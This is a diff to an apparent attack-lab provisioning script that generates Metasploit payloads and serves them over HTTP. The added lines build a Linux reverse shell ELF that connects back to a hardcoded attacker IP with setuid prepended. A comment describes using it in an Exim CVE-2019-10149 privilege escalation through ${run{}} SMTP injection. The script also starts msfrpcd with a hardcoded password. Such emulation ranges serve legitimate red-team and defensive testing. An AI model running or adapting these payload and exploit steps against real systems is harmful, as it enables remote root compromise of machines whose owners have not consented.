@@ -11,6 +11,15 @@ su vagrant -c 'msfrpcd -P msfpassword'
 PAYLOAD_DIR=/opt/payloads
 mkdir -p "$PAYLOAD_DIR"
 msfvenom -p windows/meterpreter/bind_tcp LPORT=4444 -f exe -o "$PAYLOAD_DIR/windows_bind_meterpreter_4444.exe"
+
+# x64 reverse shell for the Exim CVE-2019-10149 privesc. The emulation wrapper
+# downloads this to the target, SMTP-injects ${run{}} to make it SUID root,
+# then executes it — it connects back to a multi/handler on the attacker
+# (see privesc_exim_deliver_message). LHOST is hardcoded to the lab's attacker
+# IP; LPORT 8183 avoids collisions with the apport (8181) and windscribe (8182)
+# reverse handlers.
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.168.0.100 LPORT=8183 PrependSetuid=true PrependSetgid=true -f elf -o "$PAYLOAD_DIR/linux_x64_reverse_shell_8183.elf"
+
 setsid python3 -m http.server 8000 --bind 0.0.0.0 --directory "$PAYLOAD_DIR" </dev/null >/var/log/payload-http.log 2>&1 &
 
 sudo apt update
